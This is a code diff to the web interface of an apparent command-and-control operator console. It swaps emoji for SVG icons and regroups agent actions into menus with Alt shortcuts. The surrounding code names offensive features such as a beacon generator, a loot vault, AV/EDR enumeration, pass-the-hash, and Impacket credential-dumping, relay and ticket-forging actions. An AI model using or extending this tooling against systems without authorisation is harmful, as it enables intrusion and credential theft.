+<symbol id="i-help" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round"><circle cx="12" cy="12" r="8.6"/><path d="M9.5 9.4a2.6 2.6 0 1 1 3.4 2.5c-.7.3-1 .9-1 1.6v.5"/><path d="M12 17.3h.01"/></symbol>
+<symbol id="i-radar" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round"><path d="M12 3.4a8.6 8.6 0 1 0 8.6 8.6"/><path d="M12 7.4a4.6 4.6 0 1 0 4.6 4.6"/><path d="M12 12 19.4 5.6"/><circle cx="12" cy="12" r="1.4"/></symbol>
+<symbol id="i-crown" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M2.8 17.4 4.4 6.6l4.8 4.2L12 4.6l2.8 6.2 4.8-4.2 1.6 10.8z"/><path d="M3.6 20.4h16.8"/></symbol>
+<symbol id="i-bolt" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M13.6 2.6 5.4 13.8h5.2l-1 7.6 8.2-11.4h-5.2z"/></symbol>
+<symbol id="i-save" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4.4 4.4h11.4l3.8 3.8v11.4H4.4z"/><path d="M8.2 4.4v4.4h6.6V4.4"/><path d="M8.2 13h6.6v6.6H8.2z"/></symbol>
+<symbol id="i-search" viewBox="0 0 24 24" stroke-width="1.7" stroke-linecap="round"><circle cx="10.6" cy="10.6" r="6.4"/><path d="M15.4 15.4 20.4 20.4"/></symbol>
+<symbol id="i-books" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M3.8 4.6h6.2v14.8H3.8zM14 4.6h6.2v14.8H14z"/><path d="M3.8 8.4h6.2M14 8.4h6.2M10.4 19.4H14"/></symbol>
+<symbol id="i-trash" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4.4 7h15.2M9.4 7V4.6h5.2V7"/><path d="M6.6 7l.9 12.2a1.6 1.6 0 0 0 1.6 1.5h5.8a1.6 1.6 0 0 0 1.6-1.5L17.4 7"/><path d="M10.6 11v6M13.4 11v6"/></symbol>
+<symbol id="i-pencil" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M16.4 3.8 20.2 7.6 8.5 19.3l-4.7.9.9-4.7z"/><path d="M14.2 6 18 9.8"/></symbol>
+<symbol id="i-bomb" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><circle cx="10.4" cy="14.6" r="6.2"/><path d="M14.9 10.1 17.6 7.4"/><path d="M17.6 7.4c0-1.8 1.4-3.2 3.2-3.2"/><path d="M15.6 4.4l.9 2.3 2.3.9"/></symbol>
+<symbol id="i-clipboard" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M9.2 4.6H6.8v16.2h10.4V4.6h-2.4"/><path d="M9.2 2.9h5.6v3.4H9.2z"/><path d="M9.4 11h5.2M9.4 14.6h5.2"/></symbol>
+<symbol id="i-refresh" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M19.8 9.6A8.4 8.4 0 0 0 5.4 6.6L3.6 8.4"/><path d="M3.6 4v4.4H8"/><path d="M4.2 14.4a8.4 8.4 0 0 0 14.4 3l1.8-1.8"/><path d="M20.4 20v-4.4H16"/></symbol>
+<symbol id="i-plus" viewBox="0 0 24 24" stroke-width="1.8" stroke-linecap="round"><path d="M12 5.4v13.2M5.4 12h13.2"/></symbol>
+<symbol id="i-minus" viewBox="0 0 24 24" stroke-width="1.8" stroke-linecap="round"><path d="M5.4 12h13.2"/></symbol>
+<symbol id="i-fit" viewBox="0 0 24 24" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M4 9.2V4h5.2M14.8 4H20v5.2M20 14.8V20h-5.2M9.2 20H4v-5.2"/></symbol>
+<symbol id="i-book" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4.2 4.4h5.2A2.6 2.6 0 0 1 12 7v12.6a2 2 0 0 0-2-2H4.2z"/><path d="M19.8 4.4h-5.2A2.6 2.6 0 0 0 12 7v12.6a2 2 0 0 1 2-2h5.8z"/></symbol>
+<symbol id="i-chart" viewBox="0 0 24 24" stroke-width="1.7" stroke-linecap="round"><path d="M3.8 20.2h16.4"/><path d="M7.4 20.2v-8.4M12 20.2V6.2M16.6 20.2v-5.4"/></symbol>
+<symbol id="i-hourglass" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M6.8 3.6h10.4M6.8 20.4h10.4"/><path d="M8.2 3.6v3.2L12 11l3.8-4.2V3.6M8.2 20.4v-3.2L12 13l3.8 4.2v3.2"/></symbol>
+<symbol id="i-eye" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M2.4 12S6 6 12 6s9.6 6 9.6 6-3.6 6-9.6 6-9.6-6-9.6-6z"/><circle cx="12" cy="12" r="2.8"/></symbol>
+<symbol id="i-rec" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5.6" fill="currentColor" stroke="none"/></symbol>
+<symbol id="i-chevron" viewBox="0 0 24 24" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round"><path d="M9.4 5.4 16 12l-6.6 6.6"/></symbol>
+<symbol id="i-external" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M13.6 4.4h6v6M19.6 4.4 10.4 13.6"/><path d="M18 14.6v4a1.6 1.6 0 0 1-1.6 1.6H5.6A1.6 1.6 0 0 1 4 18.6V7.8a1.6 1.6 0 0 1 1.6-1.6h4"/></symbol>
+<symbol id="i-archive" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4 7.8h16v12.4H4z"/><path d="M2.8 3.8h18.4v4H2.8z"/><path d="M10 12h4"/></symbol>
+<symbol id="i-image" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M3.4 4.8h17.2v14.4H3.4z"/><circle cx="8.6" cy="10" r="1.8"/><path d="M3.4 16.8 9 11.8l3.8 3.6 3.2-2.6 4.6 4"/></symbol>
+<symbol id="i-cert" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="9.4" r="5.4"/><path d="M8.8 14.1 7.6 21.2 12 18.6l4.4 2.6-1.2-7.1"/></symbol>
+<symbol id="i-database" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round"><path d="M19.6 6.2c0 1.6-3.4 2.8-7.6 2.8S4.4 7.8 4.4 6.2 7.8 3.4 12 3.4s7.6 1.2 7.6 2.8z"/><path d="M4.4 6.2v11.6c0 1.6 3.4 2.8 7.6 2.8s7.6-1.2 7.6-2.8V6.2"/><path d="M4.4 12c0 1.6 3.4 2.8 7.6 2.8s7.6-1.2 7.6-2.8"/></symbol>
+<symbol id="i-scissors" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round"><circle cx="6.4" cy="6.4" r="2.6"/><circle cx="6.4" cy="17.6" r="2.6"/><path d="M8.6 8.2 20 19.6M20 4.4 8.6 15.8"/></symbol>
+<symbol id="i-chat" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M20.4 15.2a1.8 1.8 0 0 1-1.8 1.8H8.2L4 20.6V5.4a1.8 1.8 0 0 1 1.8-1.8h12.8a1.8 1.8 0 0 1 1.8 1.8z"/><path d="M8.4 8.6h7.2M8.4 12h4.8"/></symbol>
+<symbol id="i-cloud" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M7 18.4a4.4 4.4 0 0 1-.5-8.8 5.8 5.8 0 0 1 11.2 1.1 3.9 3.9 0 0 1-.7 7.7z"/></symbol>
+<symbol id="i-mail" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M3.4 5.4h17.2v13.2H3.4z"/><path d="M3.4 6.4 12 13l8.6-6.6"/></symbol>
+<symbol id="i-git" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round"><circle cx="6.6" cy="6.2" r="2.6"/><circle cx="6.6" cy="18.2" r="2.6"/><circle cx="17.4" cy="9.4" r="2.6"/><path d="M6.6 8.8v6.8M17.4 12v1.2a3 3 0 0 1-3 3H9.4"/></symbol>
+<symbol id="i-target" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round"><circle cx="12" cy="12" r="8.4"/><circle cx="12" cy="12" r="4.4"/><circle cx="12" cy="12" r="1"/></symbol>
+<symbol id="i-link" viewBox="0 0 24 24" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M10.2 13.8a3.6 3.6 0 0 0 5.1 0l3.1-3.1a3.6 3.6 0 0 0-5.1-5.1l-1.3 1.3"/><path d="M13.8 10.2a3.6 3.6 0 0 0-5.1 0l-3.1 3.1a3.6 3.6 0 0 0 5.1 5.1l1.3-1.3"/></symbol>
+</svg>
 <div id="app">
   <header>
     <img src="/logo.gif" alt="Trash Panda Paws"
@@ -6103,14 +6405,14 @@ header .info{font-size:11px;color:var(--text2)}
     <div class="spacer"></div>
     <span class="status-dot"></span>
     <span class="info" id="server-info">Listening</span>
-    <button class="topbar-ico-btn" onclick="showBeaconGen()" title="Beacon Generator">&#128640;</button>
-    <button class="topbar-ico-btn" onclick="showListeners()" title="Listeners">&#128225;</button>
-    <button class="topbar-ico-btn" onclick="showTunnel()" title="Tunnel">&#128268;</button>
+    <button class="topbar-ico-btn" onclick="showBeaconGen()" title="Beacon Generator"><svg class="ico" aria-hidden="true"><use href="#i-rocket"></use></svg></button>
+    <button class="topbar-ico-btn" onclick="showListeners()" title="Listeners"><svg class="ico" aria-hidden="true"><use href="#i-antenna"></use></svg></button>
+    <button class="topbar-ico-btn" onclick="showTunnel()" title="Tunnel"><svg class="ico" aria-hidden="true"><use href="#i-plug"></use></svg></button>
     <button class="topbar-ico-btn" onclick="showOperatorShell()" title="Operator Shell"><span class="opshell-glyph">&gt;<span class="opshell-cursor">_</span></span></button>
-    <button class="topbar-ico-btn" onclick="showLootViewer()" title="Loot">&#128142;</button>
-    <button class="topbar-ico-btn" onclick="showServerLog()" title="Server Log">&#128220;</button>
+    <button class="topbar-ico-btn" onclick="showLootViewer()" title="Loot"><svg class="ico" aria-hidden="true"><use href="#i-gem"></use></svg></button>
+    <button class="topbar-ico-btn" onclick="showServerLog()" title="Server Log"><svg class="ico" aria-hidden="true"><use href="#i-log"></use></svg></button>
     <div class="bell-wrap">
-      <button class="bell-btn" onclick="toggleNotifPanel()" title="Notifications">&#128276;<span class="bell-badge" id="bell-badge"></span></button>
+      <button class="bell-btn" onclick="toggleNotifPanel()" title="Notifications"><svg class="ico" aria-hidden="true"><use href="#i-bell"></use></svg><span class="bell-badge" id="bell-badge"></span></button>
       <div class="notif-panel" id="notif-panel">
         <div class="notif-header">
           <span>Notifications</span>
@@ -6122,11 +6424,11 @@ header .info{font-size:11px;color:var(--text2)}
       </div>
     </div>
     <div class="gear-wrap">
-      <button class="gear-btn" onclick="toggleSettings()" title="Server Settings">&#9881;</button>
+      <button class="gear-btn" onclick="toggleSettings()" title="Server Settings"><svg class="ico" aria-hidden="true"><use href="#i-gear"></use></svg></button>
       <div class="settings-panel" id="settings-panel">
         <div class="settings-header">
-          <span>&#9881; Server Configuration</span>
-          <button onclick="toggleSettings()">&#10005;</button>
+          <span><svg class="ico" aria-hidden="true"><use href="#i-gear"></use></svg> Server Configuration</span>
+          <button onclick="toggleSettings()"><svg class="ico" aria-hidden="true"><use href="#i-close"></use></svg></button>
         </div>
         <div class="settings-body" id="settings-body">
           <div style="padding:20px;text-align:center;color:var(--text2)">Loading...</div>
@@ -6147,7 +6449,7 @@ header .info{font-size:11px;color:var(--text2)}
 <div class="toast-container" id="toast-container"></div>
 <div id="token-gate">
   <div class="tg-box">
-    <h2>&#128274; Operator token</h2>
+    <h2><svg class="ico" aria-hidden="true"><use href="#i-lock"></use></svg> Operator token</h2>
     <p>The server's startup banner names the file it is in, on the <code>Token:</code> line. Kept in this tab only, and sent as a header, never in a URL.</p>
     <div id="tg-error">That token was rejected. Enter it again.</div>
     <input id="tg-input" type="password" aria-label="Operator token" autocomplete="off" spellcheck="false" placeholder="operator token"
@@ -6157,8 +6459,8 @@ header .info{font-size:11px;color:var(--text2)}
 </div>
 <div class="srvlog-drawer" id="srvlog-drawer">
   <div class="srvlog-header">
-    <span>&#128220; Server Log</span>
-    <button onclick="closeSrvLog()">&#10005;</button>
+    <span><svg class="ico" aria-hidden="true"><use href="#i-log"></use></svg> Server Log</span>
+    <button onclick="closeSrvLog()"><svg class="ico" aria-hidden="true"><use href="#i-close"></use></svg></button>
   </div>
   <div class="srvlog-controls" id="srvlog-controls"></div>
   <div class="srvlog-body" id="srvlog-body"></div>
@@ -6180,7 +6482,7 @@ function toast(type, title, msg, duration){
   if(c){
     const el = document.createElement("div");
     el.className = "toast t-"+type;
-    const icons = {success:"&#9989;",warning:"&#9888;",error:"&#10060;",info:"&#128276;"};
+    const icons = {success:ico("check"),warning:ico("warn"),error:ico("x-circle"),info:ico("bell")};
     el.innerHTML = '<span class="t-icon">'+(icons[type]||icons.info)+'</span>'
       +'<div class="t-body"><div class="t-title">'+title+'</div>'
       +'<div class="t-msg">'+msg+'</div></div>';
@@ -6221,7 +6523,7 @@ function renderNotifList(){
   if(!list) return;
   if(!notifLog.length){ list.innerHTML='<div class="notif-empty">No notifications yet</div>'; return; }
   list.innerHTML = "";
-  const icons = {success:"&#9989;",warning:"&#9888;",error:"&#10060;",info:"&#128276;"};
+  const icons = {success:ico("check"),warning:ico("warn"),error:ico("x-circle"),info:ico("bell")};
   notifLog.forEach((n,i) => {
     const el = document.createElement("div");
     el.className = "notif-item t-"+n.type+(i<unreadCount?" unread":"");
@@ -6363,27 +6665,10 @@ async function renderAgentView(id){
       ${info.proxy_active ? '<span class="tag" style="background:#1a6e1a">PROXY: '+esc(info.proxy_active)+'</span>' : ''}
       ${info.last_channel === 'dns' ? '<span class="tag" style="background:#6e5a1a" title="The last contact from this agent came over DNS. A task is delivered once and its result is never reported, so queue one here and it will run with no outcome shown. The one thing this agent can still tell you is why it is stuck -- see Stuck below, if it has said.">VIA DNS</span>' : ''}
       ${info.stuck ? `<div class="ai-warns" style="margin-top:6px"><b>Stuck:</b> ${esc(info.stuck.summary)}${info.stuck.dns_answered ? '' : ' <i>(the resolver did not answer, so nothing can leave)</i>'}</div>` : ''}
-      ${info.c2_profile && info.c2_profile.active ? '<span class="tag" style="background:#4a1a6e;cursor:pointer" onclick="showBeaconConfig()" title="Click for details">&#128737; C2 Profile</span>' : '<span class="tag" style="background:#333;opacity:0.5">No C2 Profile</span>'}
+      ${info.c2_profile && info.c2_profile.active ? '<span class="tag" style="background:#4a1a6e;cursor:pointer" onclick="showBeaconConfig()" title="Click for details">'+ico('shield')+' C2 Profile</span>' : '<span class="tag" style="background:#333;opacity:0.5">No C2 Profile</span>'}
     </div>
     <div class="terminal-wrap">
-      <div class="toolbar">
-        <button onclick="openFileBrowser()"><span class="ico">&#128194;</span> Files</button>
-        <button onclick="triggerUpload()"><span class="ico">&#11014;</span> Upload</button>
-        <button onclick="promptDownload()"><span class="ico">&#11015;</span> Download</button>
-        <button onclick="quickCmd('shell','whoami','whoami')"><span class="ico">&#128100;</span> whoami</button>
-        <button onclick="quickCmd('shell','id','id')"><span class="ico">&#128273;</span> id</button>
-        <button onclick="quickCmd('shell','uname -a','sysinfo')"><span class="ico">&#128187;</span> sysinfo</button>
-        <button onclick="showProcs()"><span class="ico">&#9881;</span> procs</button>
-        <button onclick="runAvEnum()"><span class="ico">&#128737;</span> AV/EDR</button>
-        <button onclick="showNetstat()"><span class="ico">&#127760;</span> netstat</button>
-        <button onclick="showBeaconConfig()"><span class="ico">&#9881;</span> Beacon</button>
-        <button onclick="showPivotMap()"><span class="ico">&#127760;</span> Pivot Map</button>
-        <button onclick="showImpacketMenu(this)"><span class="ico">&#9876;</span> Impacket</button>
-        <button onclick="showRdpDialog()"><span class="ico">&#128424;</span> RDP/VNC</button>
-        <button onclick="showLootViewer()"><span class="ico">&#128142;</span> Loot</button>
-        <button onclick="showAgentLog()"><span class="ico">&#128196;</span> Agent Log</button>
-        <button onclick="showHelp()"><span class="ico">&#10067;</span> Help</button>
-      </div>
+      <div class="toolbar">${actGroupBar()}</div>
       <div class="terminal-split">
         <div class="terminal-left">
           <div class="terminal" id="terminal"></div>
@@ -6392,7 +6677,7 @@ async function renderAgentView(id){
         <div class="side-panel" id="side-panel">
           <div class="side-panel-header">
             <span class="title" id="panel-title">Panel</span>
-            <button onclick="closePanel()">✕</button>
+            <button onclick="closePanel()">${ico('close')}</button>
           </div>
           <div class="side-panel-body" id="panel-body"></div>
         </div>
@@ -6401,7 +6686,7 @@ async function renderAgentView(id){
         <span class="prompt">${esc(id)} &#10095;</span>
         <div style="flex:1;position:relative">
           <span class="ghost" id="ac-ghost"></span>
-          <input id="cmd-input" placeholder="Type a command... (Tab to complete)" autocomplete="off" style="width:100%;position:relative;z-index:1;background:rgba(0,0,0,0.5)">
+          <input id="cmd-input" placeholder="Type a command... (Tab to complete)" autocomplete="off" style="width:100%;position:relative;z-index:1">
           <div class="ac-dropdown" id="ac-dropdown"></div>
         </div>
         <button onclick="sendCmd()">Send</button>
@@ -6417,6 +6702,191 @@ async function renderAgentView(id){
   input.addEventListener("keydown", handleInputKey);
   input.addEventListener("input", updateAutocomplete);
   input.focus();
+}
+
+// ── Agent actions ──
+// The sixteen things that can be done to the selected host. Until
+// 2026-12-01 they were sixteen flat buttons in one wrapping row, which at
+// 1440px took two lines and left the agent layer's own button --
+// appended by static/agent.js with margin-left:auto -- wherever the wrap
+// happened to end. Each one said what it was called and never what it
+// did, and none had a keyboard route.
+//
+// Four groups now, each an absolute menu under its button. Every entry
+// carries a subtitle and an Alt-chord. `do` is the inline handler,
+// written out rather than dispatched by name, so a grep for a function
+// finds its call site and a dead entry is a dead grep.
+const ACT_GROUPS = [
+  {key: "files", label: "Files", icon: "folder", items: [
+    {icon: "folder-open", label: "Browse host", key: "f",
+     sub: "Walk the filesystem, download, send to loot",
+     act: "actClose();openFileBrowser()"},
+    {icon: "upload", label: "Upload a file", key: "u",
+     sub: "Push a file from this machine onto the host",
+     act: "actClose();triggerUpload()"},
+    {icon: "download", label: "Download a path", key: "d",
+     sub: "Pull a file off the host by its path",
+     act: "actClose();promptDownload()"},
+  ]},
+  {key: "recon", label: "Recon", icon: "radar", items: [
+    {icon: "user", label: "whoami", key: "w",
+     sub: "The user the beacon process runs as",
+     act: "actClose();quickCmd('shell','whoami','whoami')"},
+    {icon: "key", label: "id", key: "i",
+     sub: "Groups and privileges behind that user",
+     act: "actClose();quickCmd('shell','id','id')"},
+    {icon: "cpu", label: "sysinfo", key: "s",
+     sub: "Kernel, architecture and release",
+     act: "actClose();quickCmd('shell','uname -a','sysinfo')"},
+    {icon: "list", label: "Processes", key: "p",
+     sub: "The process list, security tooling flagged",
+     act: "actClose();showProcs()"},
+    {icon: "shield", label: "AV / EDR", key: "e",
+     sub: "Which endpoint defences are present",
+     act: "actClose();runAvEnum()"},
+    {icon: "globe", label: "Netstat", key: "n",
+     sub: "Connections and listening ports, assessed",
+     act: "actClose();showNetstat()"},
+  ]},
+  {key: "lateral", label: "Lateral", icon: "nodes", items: [
+    {icon: "nodes", label: "Pivot map", key: "m",
+     sub: "Beacons, routes and discovered hosts as a graph",
+     act: "actClose();showPivotMap()"},
+    // The anchor is handed over deliberately. showImpacketMenu positions
+    // its menu inside btn.parentElement and sets that element's
+    // `position`, so passing an entry of this menu would overwrite the
+    // group menu's own absolute placement -- and the group menu is gone
+    // by then anyway. The toolbar button is where that menu has always
+    // opened.
+    {icon: "swords", label: "Impacket", key: "k",
+     sub: "secretsdump, psexec, wmiexec and the rest",
+     act: "showImpacketMenu(actClose('lateral'))"},
+    {icon: "display", label: "RDP / VNC", key: "r",
+     sub: "Open a desktop session on a discovered host",
+     act: "actClose();showRdpDialog()"},
+  ]},
+  {key: "beacon", label: "Beacon", icon: "sliders", items: [
+    {icon: "sliders", label: "Beacon config", key: "b",
+     sub: "Sleep, jitter, profile and persistence",
+     act: "actClose();showBeaconConfig()"},
+    {icon: "gem", label: "Loot vault", key: "l",
+     sub: "Everything collected, per beacon",
+     act: "actClose();showLootViewer()"},
+    {icon: "doc", label: "Agent log", key: "g",
+     sub: "This beacon's own task log, newest last",
+     act: "actClose();showAgentLog()"},
+    {icon: "help", label: "Command reference", key: "h",
+     sub: "Every beacon verb, with its syntax",
+     act: "actClose();showHelp()"},
+  ]},
+];
+
+function actGroupBar(){
+  return ACT_GROUPS.map(g =>
+    '<button type="button" class="act-group" data-act-group="'+g.key+'"'
+    + ' onclick="showActionGroup(\''+g.key+'\', this)">'
+    + ico(g.icon) + '<span>'+g.label+'</span>'
+    + ico("chevron", "act-caret") + '</button>').join("");
+}
+
+function actAnchor(key){
+  return document.querySelector('.toolbar [data-act-group="'+key+'"]');
+}
+
+// The one outside-click listener a group menu installs, kept so closing
+// takes it away again: without this, every open left a listener behind
+// that only the next outside click removed.
+let _actCloser = null;
+
+/** Close whatever group menu is open; return `key`'s button, for a caller
+ *  that needs somewhere to hang its own menu. */
+function actClose(key){
+  const menu = document.getElementById("act-menu");
+  if(menu) menu.remove();
+  document.querySelectorAll(".act-group.open")
+    .forEach(b => b.classList.remove("open"));
+  if(_actCloser){
+    document.removeEventListener("click", _actCloser);
+    _actCloser = null;
+  }
+  return key ? actAnchor(key) : null;
+}
+
+function showActionGroup(key, btn){
+  const open = btn && btn.classList.contains("open");
+  actClose();
+  if(open) return;
+  const group = ACT_GROUPS.filter(g => g.key === key)[0];
+  const anchor = btn || actAnchor(key);
+  if(!group || !anchor) return;
+  const menu = document.createElement("div");
+  menu.id = "act-menu";
+  menu.className = "act-menu";
+  menu.innerHTML = '<div class="act-menu-head">' + ico(group.icon)
+    + '<span>' + group.label + '</span></div>'
+    + group.items.map(it =>
+        '<button type="button" class="act-item" onclick="'+it.act+'">'
+        + ico(it.icon)
+        + '<span class="act-text"><span class="act-label">'+it.label+'</span>'
+        + '<span class="act-sub">'+it.sub+'</span></span>'
+        + '<span class="act-key">Alt+'+it.key.toUpperCase()+'</span>'
+        + '</button>').join("");
+  anchor.classList.add("open");
+  const bar = anchor.parentElement;
+  bar.appendChild(menu);
+  // Placed against the button rather than against the bar: the bar is a
+  // wrapping flex row, so an absolutely positioned child's static
+  // position is wherever the wrap left off.
+  menu.style.left = Math.max(6, Math.min(anchor.offsetLeft,
+      Math.max(6, bar.clientWidth - menu.offsetWidth - 6))) + "px";
+  _actCloser = function(e){
+    if(e.target.closest("#act-menu") || e.target.closest(".act-group")) return;
+    actClose();
+  };
+  document.addEventListener("click", _actCloser);
+}
+
+// The Alt chords the menus advertise. One listener, and it returns before
+// looking at anything unless Alt alone is held: every flow this page had
+// before is a bare key inside an input -- Tab, Enter, Escape and the
+// arrows in the command line, Enter in the token prompt -- and none of
+// them is touched. preventDefault, because Alt+F on macOS would otherwise
+// put a `ƒ` on the command line as well.
+document.addEventListener("keydown", function(e){
+  if(!e.altKey || e.ctrlKey || e.metaKey) return;
+  if(!selectedAgent) return;
+  // Both spellings, because they disagree by platform: with Alt held,
+  // macOS reports e.key as the character the chord would have typed --
+  // Alt+F is "\u0192", not "f" -- while Windows and Linux report the
+  // letter. e.code is the physical key and is the same on all three.
+  const typed = (e.key || "").toLowerCase();
+  for(let gi = 0; gi < ACT_GROUPS.length; gi++){
+    const items = ACT_GROUPS[gi].items;
+    for(let ii = 0; ii < items.length; ii++){
+      const want = items[ii].key;
+      if(typed !== want && e.code !== "Key" + want.toUpperCase()) continue;
+      e.preventDefault();
+      actRun(ACT_GROUPS[gi].key, want);
+      return;
+    }
+  }
+});
+
+/** Run one entry by the keys that name it. The menu's own markup calls the
+ *  action inline; a shortcut has no element to click, so it clicks the
+ *  entry the menu would have built -- one path, not two. */
+function actRun(groupKey, itemKey){
+  const bar = document.querySelector("#content .toolbar");
+  if(!bar) return;
+  actClose();
+  showActionGroup(groupKey, actAnchor(groupKey));
+  const menu = document.getElementById("act-menu");
+  if(!menu) return;
+  const group = ACT_GROUPS.filter(g => g.key === groupKey)[0];
+  let at = -1;
+  group.items.forEach((it, i) => { if(it.key === itemKey) at = i; });
+  const buttons = menu.querySelectorAll(".act-item");
+  if(at >= 0 && buttons[at]) buttons[at].click();
 }
 
 function colorizeOutput(text){
@@ -6441,7 +6911,7 @@ function renderHistoryEntry(h){
   if(h.args) html += ' <span style="color:var(--text)">'+esc(h.args)+'</span>';
   html += '</div>';
   if(h.status==="pending"||h.status===null){
-    html += '<div class="t-pending">&#9203; waiting for agent...</div>';
+    html += '<div class="t-pending">'+ico("hourglass")+' waiting for agent...</div>';
   } else if(h.status==="ok"){
     html += '<div class="t-output">'+colorizeOutput(h.output||"(no output)")+'</div>';
   } else {
@@ -6548,6 +7018,24 @@ animateFavicon();
 function esc(s){
   if(s==null) return "";
   return String(s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;").replace(/"/g,"&quot;").replace(/'/g,"&#39;");
+}
+
+// ── Icons ──
+// One drawing per name, in the sprite at the top of <body>; this returns
+// the markup that references it. Every caller passes a literal or a key
+// out of a fixed map in this file -- nothing a beacon reported ever
+// reaches `name`, which is why it is not escaped here.
+const _icoSaid = {};
+function ico(name, cls){
+  // A sprite fails silently: a misspelt name draws nothing at all and the
+  // row merely looks a little bare, which is how a typo survives a review.
+  // So it is reported, once per name, where the operator's console shows it.
+  if(!document.getElementById("i-"+name) && !_icoSaid[name]){
+    _icoSaid[name] = 1;
+    console.error("icon sprite has no #i-" + name);
+  }
+  return '<svg class="ico' + (cls ? " "+cls : "") + '" aria-hidden="true">'
+    + '<use href="#i-' + name + '"></use></svg>';
 }
 
 function timeSince(iso){
@@ -6743,7 +7231,7 @@ async function pollProcsResult(procsCmd){
   if(detectedTools.size > 0 || beaconLine){
     html += '<div class="proc-summary">';
     if(detectedTools.size > 0){
-      html += '<div class="proc-alert"><span class="proc-alert-ico">🛡️</span><span class="proc-alert-title">Security Tools Detected ('+detectedTools.size+')</span></div>';
+      html += '<div class="proc-alert"><span class="proc-alert-ico">'+ico("shield")+'</span><span class="proc-alert-title">Security Tools Detected ('+detectedTools.size+')</span></div>';
       html += '<div class="proc-detections">';
       for(const [name, e] of detectedTools){
         const sc = EDR_SEV_COLORS[e.sev];
@@ -6757,7 +7245,7 @@ async function pollProcsResult(procsCmd){
       html += '</div>';
     }
     if(beaconLine){
-      html += '<div class="proc-beacon-info">🦝 Beacon PID '+esc(pid)+' found in process list</div>';
+      html += '<div class="proc-beacon-info">'+ico("rec")+' Beacon PID '+esc(pid)+' found in process list</div>';
     }
     html += '</div>';
   }
@@ -6825,8 +7313,8 @@ function showImpacketMenu(btn){
   html += '<button onclick="ipkRun(\'GetUserSPNs\')">GetUserSPNs (Kerberoast)</button>';
   html += '<button onclick="ipkRun(\'GetNPUsers\')">GetNPUsers (AS-REP roast)</button>';
   html += '<div class="nxc-section">Relay & Coercion</div>';
-  html += '<button onclick="showRelayKingDialog()">👑 RelayKing (relay audit)</button>';
-  html += '<button onclick="showResponderDialog()">📡 Responder (poison)</button>';
+  html += '<button onclick="showRelayKingDialog()">'+ico("crown")+' RelayKing (relay audit)</button>';
+  html += '<button onclick="showResponderDialog()">'+ico("antenna")+' Responder (poison)</button>';
   html += '<button onclick="ipkRun(\'ntlmrelayx\')">NTLMRelayx</button>';
   html += '<button onclick="ipkRun(\'smbserver\')">SMBServer (share files)</button>';
   html += '<button onclick="ipkRun(\'ticketer\')">Ticketer (golden/silver)</button>';
@@ -6964,8 +7452,8 @@ function showAvEnumDialog(){
   const panel = document.createElement("div");
   panel.className = "loot-panel";
   panel.style.minWidth = "360px";
-  panel.innerHTML = '<h2>🛡️ Remote AV/EDR Enumeration</h2>'
-    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">✕</button>'
+  panel.innerHTML = '<h2>'+ico("shield")+' Remote AV/EDR Enumeration</h2>'
+    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">'+ico("close")+'</button>'
     +'<p style="font-size:11px;color:var(--text2);margin:0 0 12px">Scans a remote host via SMB using Impacket — detects installed AV/EDR via LsarLookupNames (unprivileged), named pipes, and SCM.</p>'
     +'<div class="avenum-form">'
     +'<label>Target <input id="ave-target" placeholder="10.0.0.5"></label>'
@@ -6973,7 +7461,7 @@ function showAvEnumDialog(){
     +'<label>Username <input id="ave-user" placeholder="guest"></label>'
     +'<label>Password / Hash <input id="ave-pass" type="password" placeholder="(empty for null session)"></label>'
     +'<label class="ave-check"><input type="checkbox" id="ave-hash"> Pass-the-Hash (NTLM hash)</label>'
-    +'<button class="ave-run" onclick="runAvEnumRemote()">🛡️ Scan</button>'
+    +'<button class="ave-run" onclick="runAvEnumRemote()">'+ico("shield")+' Scan</button>'
     +'</div>';
   overlay.appendChild(panel);
   document.body.appendChild(overlay);
@@ -7007,8 +7495,8 @@ function showRdpDialog(){
   const panel = document.createElement("div");
   panel.className = "loot-panel";
   panel.style.minWidth = "380px";
-  panel.innerHTML = '<h2>&#128424; Remote Desktop / VNC</h2>'
-    +'<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">&#10005;</button>'
